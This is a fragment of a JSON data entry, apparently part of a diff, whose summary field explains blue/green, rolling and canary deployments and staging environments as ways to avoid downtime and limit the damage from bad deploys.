+    "summary": "**Two Problems, Two Fixes:**\n\n**Problem 1 — Routine Downtime:**\n- **Blue/Green deployment**: run two identical environments. New version deploys to 'green' while 'blue' serves traffic. Switch the load balancer to green only when health checks pass. Zero downtime, instant rollback by switching back.\n- **Rolling deployment**: replace instances one at a time. At least one instance always serves traffic.\n\n**Problem 2 — Bad Deploy Blast Radius:**\n- **Canary deployment**: route 5% of traffic to the new version. Monitor error rates and latency. Auto-rollback if metrics degrade. Expand to 100% only when stable.\n- **Staging environment**: a production-mirror environment where every deploy runs before touching production.\n\n**Concepts Involved:** Blue/green deployment, canary releases, rolling updates, staging environments, feature flags, automated rollback\n\n**Explore Further:**\n- Kubernetes deployment strategies: RollingUpdate, Blue/Green with ingress\n- AWS CodeDeploy canary and linear deployment configurations\n- Feature flags (LaunchDarkly) as a complement to deployment strategies"
   }
 ]
